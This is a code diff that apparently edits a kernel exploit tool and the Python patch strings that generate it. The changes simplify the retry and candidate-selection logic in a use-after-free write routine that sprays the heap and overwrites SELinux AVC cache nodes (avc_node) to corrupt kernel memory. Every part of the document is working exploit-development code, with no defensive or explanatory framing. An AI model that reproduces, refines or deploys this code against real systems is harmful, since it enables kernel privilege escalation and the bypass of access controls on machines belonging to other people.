@@ -1797,10 +1797,11 @@ static int direct_uaf_write_ex("""
          *   2 = percan (per-candidate retry with R)
          *   3 = classic (single node, upstream style)
          * In hybrid mode (--avc-schedule) every scheduled entry gets its
-         * own fresh AVC candidate(s): a failed stage invalidates the key
-         * fields (ssid/tsid) of every candidate it received, so the next B
+         * own fresh AVC candidate(s) and runs the same mode logic as a
+         * standalone mode: a failed stage invalidates the key fields
+         * (ssid/tsid) of every candidate it received, so the next B
          * trigger misses the cache and allocates a new avc_node at a new
-         * address.  Candidates are never cached, reused, or rotated. */
+         * address.  Candidates are never cached or reused. */
         {
             int rep_n = (int)(rb.ncand > 8 ? 8 : rb.ncand);
             int cur_mode = avc_mode;
@@ -1855,11 +1856,9 @@ static int direct_uaf_write_ex("""
 
             if (cur_mode == 0) {
                 /* newest: target the newest fresh candidate only. */
-                int ci = hybrid
-                    ? (rep_n - 1)
-                    : (rep_n - 1 - (round % rep_n));
+                int ci = rep_n - 1 - (round % rep_n);
                 int wfail = 0;
-                int tries = hybrid ? 1 : 4;
+                int tries = 4;
 
                 for (int t = 0; t < tries && !avc_ok; t++) {
                     (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
@@ -1898,7 +1897,7 @@ static int direct_uaf_write_ex("""
                 }
             } else if (cur_mode == 2) {
                 int wfail = 0;
-                int tries = hybrid ? 1 : 2;
+                int tries = 2;
                 int ci0 = rep_n - 1;
                 for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {
                     int ci = (ci0 - k + rep_n) % rep_n;
@@ -1923,7 +1922,7 @@ static int direct_uaf_write_ex("""
                 if (wfail)
                     break;
             } else {
-                int ci = hybrid ? (rep_n - 1) : 0;
+                int ci = 0;
                 (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,
                                        spread_ms);
                 spray_drain();
@@ -3037,7 +3036,7 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
         (
             "            } else if (cur_mode == 2) {\n"
             "                int wfail = 0;\n"
-            "                int tries = hybrid ? 1 : 2;\n"
+            "                int tries = 2;\n"
             "                int ci0 = rep_n - 1;\n"
             "                for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {\n"
             "                    int ci = (ci0 - k + rep_n) % rep_n;\n"
@@ -3048,7 +3047,7 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
             "                        sleep_ms_exact(cur_delay);\n",
             "            } else if (cur_mode == 2) {\n"
             "                int wfail = 0;\n"
-            "                int tries = hybrid ? 1 : 2;\n"
+            "                int tries = 2;\n"
             "                int ci0 = rep_n - 1;\n"
             "                for (int k = 0; k < rep_n && !avc_ok && !wfail; k++) {\n"
             "                    int ci = (ci0 - k + rep_n) % rep_n;\n"
@@ -3063,12 +3062,12 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
             "                        sleep_ms_exact(cur_delay);\n",
         ),
         (
-            "                int ci = hybrid ? (rep_n - 1) : 0;\n"
+            "                int ci = 0;\n"
             "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
             "                                       spread_ms);\n"
             "                spray_drain();\n"
             "                sleep_ms_exact(cur_delay);\n",
-            "                int ci = hybrid ? (rep_n - 1) : 0;\n"
+            "                int ci = 0;\n"
             "                if (direct_uaf_write(rb.cand[ci] + 28, spray_n,\n"
             "                                     spread_ms) < 0) {\n"
             "                    fprintf(stderr, \"[-] avc: UAF write failed\\n\");\n"
